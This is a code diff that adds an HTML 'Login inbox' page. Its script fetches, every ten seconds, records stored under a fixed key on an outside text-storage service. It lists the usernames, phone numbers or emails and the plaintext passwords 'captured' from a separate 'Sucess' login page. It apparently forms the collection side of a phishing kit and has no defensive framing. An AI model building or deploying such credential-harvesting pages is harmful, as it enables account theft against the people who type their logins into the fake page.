@@ -1,0 +1,147 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Sucess &mdash; Login inbox</title>
+    <style>
+        * { box-sizing: border-box; }
+        body {
+            margin: 0;
+            padding: 32px 16px;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            background: #fafafa;
+            color: #262626;
+        }
+        main { max-width: 860px; margin: 0 auto; }
+        header { display: flex; flex-wrap: wrap; align-items: baseline; gap: 12px; margin-bottom: 6px; }
+        h1 { margin: 0; font-size: 22px; font-weight: 600; }
+        .pill {
+            background: #eef2f6;
+            border: 1px solid #d9e0e7;
+            border-radius: 999px;
+            padding: 2px 10px;
+            font-size: 12px;
+            color: #4a5560;
+        }
+        .sub { margin: 0 0 18px; font-size: 13px; color: #737373; }
+        .bar {
+            display: flex; flex-wrap: wrap; align-items: center; gap: 10px;
+            margin-bottom: 12px; font-size: 12px; color: #737373;
+        }
+        button {
+            font: inherit; font-size: 12px;
+            padding: 5px 12px; border-radius: 6px;
+            border: 1px solid #d0d7de; background: #fff; color: #24292f;
+            cursor: pointer;
+        }
+        button:hover { background: #f3f4f6; }
+        a { color: #00376b; font-size: 13px; text-decoration: none; }
+        a:hover { text-decoration: underline; }
+        .table-wrap { background: #fff; border: 1px solid #dbdbdb; border-radius: 8px; overflow-x: auto; }
+        table { width: 100%; border-collapse: collapse; }
+        th, td {
+            padding: 10px 14px; text-align: left; font-size: 14px;
+            border-bottom: 1px solid #efefef; vertical-align: top;
+            word-break: break-word;
+        }
+        th { background: #f6f8fa; font-weight: 600; color: #57606a; font-size: 12px; text-transform: uppercase; letter-spacing: .03em; }
+        tr:last-child td { border-bottom: none; }
+        td.no { color: #8c8c8c; width: 44px; }
+        td.when { color: #57606a; white-space: nowrap; font-size: 13px; }
+        td.pw { font-family: ui-monospace, SFMono-Regular, Menlo, Consolas, monospace; font-size: 13px; }
+        .empty { padding: 34px 16px; text-align: center; color: #8c8c8c; font-size: 14px; }
+    </style>
+</head>
+<body>
+    <main>
+        <header>
+            <h1>Login inbox</h1>
+            <span class="pill" id="count">0 logins</span>
+        </header>
+        <p class="sub">Every login entered on the Sucess page lands here. Newest first &mdash; the page refreshes on its own every 10 seconds.</p>
+        <div class="bar">
+            <button type="button" id="refresh">Refresh now</button>
+            <span id="status">Loading&hellip;</span>
+            <span style="flex:1"></span>
+            <a href="./">Open the login page</a>
+        </div>
+        <div class="table-wrap">
+            <table>
+                <thead>
+                    <tr>
+                        <th>#</th>
+                        <th>When</th>
+                        <th>Username / phone / email</th>
+                        <th>Password</th>
+                    </tr>
+                </thead>
+                <tbody id="rows">
+                    <tr><td colspan="4" class="empty">Loading&hellip;</td></tr>
+                </tbody>
+            </table>
+        </div>
+    </main>
+    <script>
+        var INBOX_KEY = 'sucess-inbox-f554f8061303ffbf2731';
+        var STORE_URL = 'https://textdb.online/';
+        var rows = document.getElementById('rows');
+        var statusEl = document.getElementById('status');
+        var countEl = document.getElementById('count');
+
+        function td(text, cls) {
+            var cell = document.createElement('td');
+            if (cls) cell.className = cls;
+            cell.textContent = text;
+            return cell;
+        }
+
+        function render(entries) {
+            var list = entries.map(function (e, i) {
+                return { no: i + 1, u: e.u, p: e.p, t: e.t };
+            });
+            list.sort(function (a, b) { return (b.t || 0) - (a.t || 0) || b.no - a.no; });
+            countEl.textContent = list.length + (list.length === 1 ? ' login' : ' logins');
+            rows.textContent = '';
+            if (!list.length) {
+                var tr = document.createElement('tr');
+                var cell = document.createElement('td');
+                cell.colSpan = 4;
+                cell.className = 'empty';
+                cell.textContent = 'No logins captured yet. Entries will appear here as soon as someone logs in on the Sucess page.';
+                tr.appendChild(cell);
+                rows.appendChild(tr);
+                return;
+            }
+            list.forEach(function (e) {
+                var tr = document.createElement('tr');
+                tr.appendChild(td(String(e.no), 'no'));
+                var when = e.t ? new Date(Number(e.t)).toLocaleString() : '\u2014';
+                tr.appendChild(td(when, 'when'));
+                tr.appendChild(td(e.u == null ? '' : String(e.u)));
+                tr.appendChild(td(e.p == null ? '' : String(e.p), 'pw'));
+                rows.appendChild(tr);
+            });
+        }
+
+        function load() {
+            fetch(STORE_URL + encodeURIComponent(INBOX_KEY) + '?t=' + Date.now(), { cache: 'no-store' })
+                .then(function (res) { return res.text(); })
+                .then(function (text) {
+                    var entries = [];
+                    try { entries = JSON.parse(text || '[]'); } catch (e) {}
+                    if (!Array.isArray(entries)) entries = [];
+                    render(entries);
+                    statusEl.textContent = 'Last checked ' + new Date().toLocaleTimeString();
+                })
+                .catch(function () {
+                    statusEl.textContent = 'Could not reach the store \u2014 retrying every 10 s';
+                });
+        }
+
+        document.getElementById('refresh').addEventListener('click', load);
+        load();
+        setInterval(load, 10000);
+    </script>
+</body>
+</html>
